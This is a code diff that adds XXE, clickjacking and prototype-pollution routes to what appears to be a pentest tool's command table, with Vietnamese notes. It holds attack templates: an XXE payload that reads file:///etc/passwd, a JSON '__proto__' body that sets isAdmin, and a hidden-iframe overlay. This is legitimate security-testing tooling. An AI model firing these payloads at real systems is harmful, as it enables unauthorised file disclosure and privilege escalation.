@@ -312,6 +312,27 @@ const ROUTES = [
     payloads: ["cors"],
   },
   {
+    intent: "xxe",
+    keys: ["xxe", "xml external entity", "billion laughs", "svg xxe"],
+    tools: ["Burp", "xxe-exploiter", "curl"],
+    cmd: "curl -s -X POST https://{target}/api --data-binary @xxe.svg ; thử SYSTEM file:///etc/passwd, OOB FTP/HTTP (Collaborator), parameter entity SVG/DOCX/XLSX, blind error-based",
+    payloads: ["xxe"],
+  },
+  {
+    intent: "clickjacking",
+    keys: ["clickjacking", "x-frame-options", "frame-ancestors", "iframe overlay"],
+    tools: ["Burp", "browser devtools"],
+    cmd: "node probe/web-probe.mjs --url https://{target} ; kiểm CSP frame-ancestors + X-Frame-Options ; dựng HTML <iframe src=\"https://{target}\" style=\"opacity:0\"> + overlay để PoC",
+    payloads: ["clickjacking"],
+  },
+  {
+    intent: "prototype-pollution",
+    keys: ["prototype pollution", "prototype-pollution", "__proto__", "constructor.prototype"],
+    tools: ["Burp", "pp-finder", "curl", "node"],
+    cmd: "curl -s -X POST https://{target}/api -H \"content-type: application/json\" --data '{\"__proto__\":{\"isAdmin\":true}}' ; thử ?__proto__[polluted]=1 và constructor[prototype][x]=1 ; client-side: xem nguồn merge/qs/JSON.parse",
+    payloads: ["prototype-pollution"],
+  },
+  {
     intent: "crlf-injection",
     keys: ["crlf injection", "crlf", "http response splitting", "response splitting"],
     tools: ["curl", "Burp", "nuclei"],
